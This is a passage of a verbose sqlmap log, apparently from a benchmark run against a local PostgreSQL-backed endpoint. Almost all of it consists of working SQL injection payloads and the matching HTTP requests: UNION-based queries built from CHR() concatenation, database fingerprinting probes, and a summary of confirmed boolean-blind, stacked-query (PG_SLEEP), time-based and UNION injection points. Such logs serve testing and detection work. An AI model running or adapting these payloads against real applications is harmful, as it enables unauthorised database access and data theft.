+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(CHR(68)||CHR(83)||CHR(77)||CHR(105)||CHR(83)||CHR(97)||CHR(119)||CHR(81)||CHR(97)||CHR(72)||CHR(117)||CHR(117)||CHR(112)||CHR(110)||CHR(114)||CHR(65)||CHR(75)||CHR(73)||CHR(88)||CHR(87)||CHR(115)||CHR(79)||CHR(119)||CHR(106)||CHR(89)||CHR(121)||CHR(84)||CHR(84)||CHR(100)||CHR(75)||CHR(73)||CHR(109)||CHR(81)||CHR(79)||CHR(100)||CHR(121)||CHR(81)||CHR(121)||CHR(111)||CHR(70))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL FROM (SELECT 0 AS tCLY UNION SELECT 1 UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5 UNION SELECT 6 UNION SELECT 7 UNION SELECT 8 UNION SELECT 9 UNION SELECT 10 UNION SELECT 11 UNION SELECT 12 UNION SELECT 13 UNION SELECT 14) AS liHB-- TSDL
+[09:56:00] [TRAFFIC OUT] HTTP request [#54]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2868%29%7C%7CCHR%2883%29%7C%7CCHR%2877%29%7C%7CCHR%28105%29%7C%7CCHR%2883%29%7C%7CCHR%2897%29%7C%7CCHR%28119%29%7C%7CCHR%2881%29%7C%7CCHR%2897%29%7C%7CCHR%2872%29%7C%7CCHR%28117%29%7C%7CCHR%28117%29%7C%7CCHR%28112%29%7C%7CCHR%28110%29%7C%7CCHR%28114%29%7C%7CCHR%2865%29%7C%7CCHR%2875%29%7C%7CCHR%2873%29%7C%7CCHR%2888%29%7C%7CCHR%2887%29%7C%7CCHR%28115%29%7C%7CCHR%2879%29%7C%7CCHR%28119%29%7C%7CCHR%28106%29%7C%7CCHR%2889%29%7C%7CCHR%28121%29%7C%7CCHR%2884%29%7C%7CCHR%2884%29%7C%7CCHR%28100%29%7C%7CCHR%2875%29%7C%7CCHR%2873%29%7C%7CCHR%28109%29%7C%7CCHR%2881%29%7C%7CCHR%2879%29%7C%7CCHR%28100%29%7C%7CCHR%28121%29%7C%7CCHR%2881%29%7C%7CCHR%28121%29%7C%7CCHR%28111%29%7C%7CCHR%2870%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL%20FROM%20%28SELECT%200%20AS%20tCLY%20UNION%20SELECT%201%20UNION%20SELECT%202%20UNION%20SELECT%203%20UNION%20SELECT%204%20UNION%20SELECT%205%20UNION%20SELECT%206%20UNION%20SELECT%207%20UNION%20SELECT%208%20UNION%20SELECT%209%20UNION%20SELECT%2010%20UNION%20SELECT%2011%20UNION%20SELECT%2012%20UNION%20SELECT%2013%20UNION%20SELECT%2014%29%20AS%20liHB--%20TSDL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [INFO] GET parameter 'name' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'Generic UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (NULL) - 1 to 20 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:56:00] [DEBUG] checking for parameter length constraining mechanisms
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (7761=                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                7761) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- nfcY
+[09:56:00] [TRAFFIC OUT] HTTP request [#55]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%287761%3D%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%207761%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20nfcY HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [DEBUG] checking for filtered characters
+GET parameter 'name' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+[09:56:00] [DEBUG] used the default behavior, running in batch mode
+sqlmap identified the following injection point(s) with a total of 50 HTTP(s) requests:
+---
+Parameter: name (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: name=Widget' AND 1973=1973-- vZRg
+    Vector: AND [INFERENCE]
+
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: name=Widget';SELECT PG_SLEEP(5)--
+    Vector: ;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)--
+
+    Type: time-based blind
+    Title: PostgreSQL > 8.1 AND time-based blind
+    Payload: name=Widget' AND 5356=(SELECT 5356 FROM PG_SLEEP(5))-- aNVX
+    Vector: AND [RANDNUM]=(CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: name=Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(CHR(68)||CHR(83)||CHR(77)||CHR(105)||CHR(83)||CHR(97)||CHR(119)||CHR(81)||CHR(97)||CHR(72)||CHR(117)||CHR(117)||CHR(112)||CHR(110)||CHR(114)||CHR(65)||CHR(75)||CHR(73)||CHR(88)||CHR(87)||CHR(115)||CHR(79)||CHR(119)||CHR(106)||CHR(89)||CHR(121)||CHR(84)||CHR(84)||CHR(100)||CHR(75)||CHR(73)||CHR(109)||CHR(81)||CHR(79)||CHR(100)||CHR(121)||CHR(81)||CHR(121)||CHR(111)||CHR(70))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- Ztuu
+    Vector:  UNION ALL SELECT [QUERY],NULL[GENERIC_SQL_COMMENT]
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[09:56:00] [DEBUG] used the default behavior, running in batch mode
+[09:56:00] [INFO] the back-end DBMS is PostgreSQL
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(67)||CHR(111)||CHR(99)||CHR(107)||CHR(114)||CHR(111)||CHR(97)||CHR(99)||CHR(104)||CHR(68)||CHR(66)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- ZofV
+[09:56:00] [TRAFFIC OUT] HTTP request [#56]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2867%29%7C%7CCHR%28111%29%7C%7CCHR%2899%29%7C%7CCHR%28107%29%7C%7CCHR%28114%29%7C%7CCHR%28111%29%7C%7CCHR%2897%29%7C%7CCHR%2899%29%7C%7CCHR%28104%29%7C%7CCHR%2868%29%7C%7CCHR%2866%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20ZofV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(82)||CHR(101)||CHR(100)||CHR(115)||CHR(104)||CHR(105)||CHR(102)||CHR(116)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- Vgbs
+[09:56:00] [TRAFFIC OUT] HTTP request [#57]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2882%29%7C%7CCHR%28101%29%7C%7CCHR%28100%29%7C%7CCHR%28115%29%7C%7CCHR%28104%29%7C%7CCHR%28105%29%7C%7CCHR%28102%29%7C%7CCHR%28116%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20Vgbs HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(71)||CHR(114)||CHR(101)||CHR(101)||CHR(110)||CHR(112)||CHR(108)||CHR(117)||CHR(109)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- cDhe
+[09:56:00] [TRAFFIC OUT] HTTP request [#58]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2871%29%7C%7CCHR%28114%29%7C%7CCHR%28101%29%7C%7CCHR%28101%29%7C%7CCHR%28110%29%7C%7CCHR%28112%29%7C%7CCHR%28108%29%7C%7CCHR%28117%29%7C%7CCHR%28109%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20cDhe HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(89)||CHR(101)||CHR(108)||CHR(108)||CHR(111)||CHR(119)||CHR(98)||CHR(114)||CHR(105)||CHR(99)||CHR(107)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- ROss
+[09:56:00] [TRAFFIC OUT] HTTP request [#59]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2889%29%7C%7CCHR%28101%29%7C%7CCHR%28108%29%7C%7CCHR%28108%29%7C%7CCHR%28111%29%7C%7CCHR%28119%29%7C%7CCHR%2898%29%7C%7CCHR%28114%29%7C%7CCHR%28105%29%7C%7CCHR%2899%29%7C%7CCHR%28107%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20ROss HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(69)||CHR(110)||CHR(116)||CHR(101)||CHR(114)||CHR(112)||CHR(114)||CHR(105)||CHR(115)||CHR(101)||CHR(68)||CHR(66)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- Mgxy
+[09:56:00] [TRAFFIC OUT] HTTP request [#60]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2869%29%7C%7CCHR%28110%29%7C%7CCHR%28116%29%7C%7CCHR%28101%29%7C%7CCHR%28114%29%7C%7CCHR%28112%29%7C%7CCHR%28114%29%7C%7CCHR%28105%29%7C%7CCHR%28115%29%7C%7CCHR%28101%29%7C%7CCHR%2868%29%7C%7CCHR%2866%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20Mgxy HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(89)||CHR(66)||CHR(45)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- XlUo
+[09:56:00] [TRAFFIC OUT] HTTP request [#61]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2889%29%7C%7CCHR%2866%29%7C%7CCHR%2845%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20XlUo HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(111)||CHR(112)||CHR(101)||CHR(110)||CHR(71)||CHR(97)||CHR(117)||CHR(115)||CHR(115)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- tZqN
+[09:56:00] [TRAFFIC OUT] HTTP request [#62]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%28111%29%7C%7CCHR%28112%29%7C%7CCHR%28101%29%7C%7CCHR%28110%29%7C%7CCHR%2871%29%7C%7CCHR%2897%29%7C%7CCHR%28117%29%7C%7CCHR%28115%29%7C%7CCHR%28115%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20tZqN HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN (AURORA_VERSION() LIKE (CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- IYxu
+[09:56:00] [TRAFFIC OUT] HTTP request [#63]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28AURORA_VERSION%28%29%20LIKE%20%28CHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20IYxu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(SELECT (CASE WHEN ([1,2,3][2]=2) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- qlpy
+[09:56:00] [TRAFFIC OUT] HTTP request [#64]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28%5B1%2C2%2C3%5D%5B2%5D%3D2%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20qlpy HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [DEBUG] performed 1 query in 0.02 seconds
+back-end DBMS: PostgreSQL
+[09:56:00] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0955am.csv'
+
+[*] ending @ 09:56:00 /2026-11-18/
+
